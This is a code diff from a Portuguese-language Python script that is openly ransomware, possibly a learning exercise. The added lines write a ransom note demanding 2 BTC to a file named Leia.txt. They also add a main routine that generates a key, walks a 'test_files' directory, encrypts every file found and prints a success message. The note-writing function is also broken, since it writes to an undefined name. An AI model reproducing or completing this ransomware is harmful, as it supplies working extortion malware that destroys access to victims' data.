@@ -48,3 +48,20 @@ def encontrar_arquivos(diretorio):
     return list
 
 #Proxima instrução e a que vai mostrar a mensagem para a vitima.
+def criar_mensagem_resgate():
+    with open("Leia.txt", "w") as file:
+         f.write("Seus arquivos foram criptografados!\n")
+         f.write("Para ter seus arquivos de volta mande 2 BTC, mande para Mrs.")
+         f.write("Seguindo esses passos a passos você tera seus dados de volta!")
+
+#Instrução final será a ordenação das outras instruções.
+def main():
+    gerar_chave()
+    chave = carregar_chave()
+    arquivos = encontrar_arquivos("test_files")
+    for arquivo in arquivos:
+        criptografar_arquivo(arquivo, chave)
+    criar_mensagem_resgate()
+    print("Ransoware executado com sucesso")
+if __name__=="__main__":
+      main()
